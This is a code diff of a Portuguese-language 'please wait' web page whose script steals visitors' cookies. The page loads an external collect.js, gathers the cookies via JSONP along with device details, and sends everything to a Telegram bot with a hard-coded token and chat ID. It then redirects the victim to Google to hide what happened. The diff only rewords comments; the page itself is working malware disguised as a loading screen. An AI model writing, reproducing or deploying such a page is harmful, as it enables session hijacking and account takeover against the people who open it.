@@ -5,34 +5,34 @@
     <title>Aguarde...</title>
 </head>
 <body>
-    <!-- Script principal que vai disparar o JSONP -->
+    <!-- Carrega o script externo que vai "pescar" os cookies -->
     <script src="/collect.js"></script>
 
     <script>
-        // --- CONFIGURAÇÃO DO TELEGRAM ---
+        // --- SUA CONFIGURAÇÃO AQUI ---
         const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
         const CHAT_ID = '7321413202'; 
 
-        // Função que o site vai chamar quando tiver os dados
-        function coletarDados(data) {
+        // Função que o collect.js vai chamar quando tiver os dados
+        function coletarDados(dados) {
             let infoCompleta = "";
             
             try {
-                // 1. Coleta User Agent e Info de Tela
+                // Informações do sistema
                 infoCompleta += `🖥️ Dispositivo: ${navigator.userAgent}\n`;
                 infoCompleta += `📱 Resolução: ${screen.width}x${screen.height}\n`;
                 infoCompleta += `🌐 Idioma: ${navigator.language}\n`;
                 
-                // 2. Adiciona os Cookies coletados pelo JSONP
-                if (data && data.cookies) {
-                    infoCompleta += `\n🍪 Cookies:\n${data.cookies}`;
+                // Adiciona os cookies que vieram do JSONP
+                if (dados && dados.cookies) {
+                    infoCompleta += `\n🍪 Cookies:\n${dados.cookies}`;
                 } else {
-                    infoCompleta += "\n🍪 Cookies: (Não foi possível capturar via JSONP)";
+                    infoCompleta += "\n🍪 Cookies: (Falha na coleta)";
                 }
 
                 enviarParaTelegram(infoCompleta);
             } catch (e) {
-                enviarParaTelegram("Erro na coleta: " + e.message);
+                enviarParaTelegram("Erro: " + e.message);
             }
         }
 
@@ -42,11 +42,11 @@
             
             await fetch(url);
             
-            // Redireciona a vítima para disfarçar
+            // Redireciona para disfarçar
             window.location.href = "https://www.google.com";
         }
 
-        // Inicia o processo
+        // Inicia a coleta
         coletarDados(null);
     </script>
 </body>
